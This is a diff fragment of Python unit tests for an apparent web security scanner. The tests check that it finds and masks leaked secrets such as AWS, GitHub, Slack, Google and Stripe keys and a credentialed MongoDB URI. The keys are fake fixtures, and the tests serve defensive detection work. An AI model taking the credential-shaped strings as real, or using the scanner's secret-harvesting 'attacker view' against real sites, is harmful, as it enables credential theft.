                                            b'"sourcesContent": ["const stripe = \'sk_' + b'live_' + b'abcdefghijklmnopqrstuvwx\'"]}',  # split: a fake key, not a real one
                      "/favicon.ico": b"\x00\x00\x01\x00\x01\x00\x10\x10" + bytes(range(64))}
@@ -3442,7 +3794,7 @@ class TestWebCheck(unittest.TestCase):
                        "Stripe live secret key", "Source map", "Internal network IP", "Telltale HTML comment"):
             self.assertIn(needle, t)
         aws = next(f for f in r["findings"] if "AWS" in f["title"])
-        self.assertNotIn("AKIAQWERTYUIOPASDFGH", aws["evidence"])            # masked: the report never repeats the secret
+        self.assertNotIn(FAKE_AWS_KEY, aws["evidence"])            # masked: the report never repeats the secret
         self.assertTrue(aws["url"].endswith("/static/app.js"))
         intel = r["intel"]
         self.assertIn("dev@vuln.example", intel["emails"]); self.assertEqual(intel["private_ips"], ["10.1.2.3"])
@@ -4362,7 +4714,7 @@ class TestSelfHealing(unittest.TestCase):
 
 class TestAttackerView(unittest.TestCase):
     def test_secrets(self):
-        txt = ('a="AKIAQWERTYUIOPASDFGH" b="ghp_' + "a" * 36 + '" c="xoxb-123456789012-abcdefghij" '
+        txt = ('a="' + FAKE_AWS_KEY + '" b="ghp_' + "a" * 36 + '" c="xoxb-123456789012-abcdefghij" '
                'd="AIza' + "B" * 35 + '" e="sk_live_' + "c" * 24 + '" mongodb+srv://admin:s3cret@db.example.net/x')
         kinds = {f["kind"].split(" (")[0] for f in dork.find_secrets(txt, "x.js")}
         self.assertEqual(kinds, {"AWS access key", "GitHub token", "Slack token", "Google API key", "Stripe live secret key",
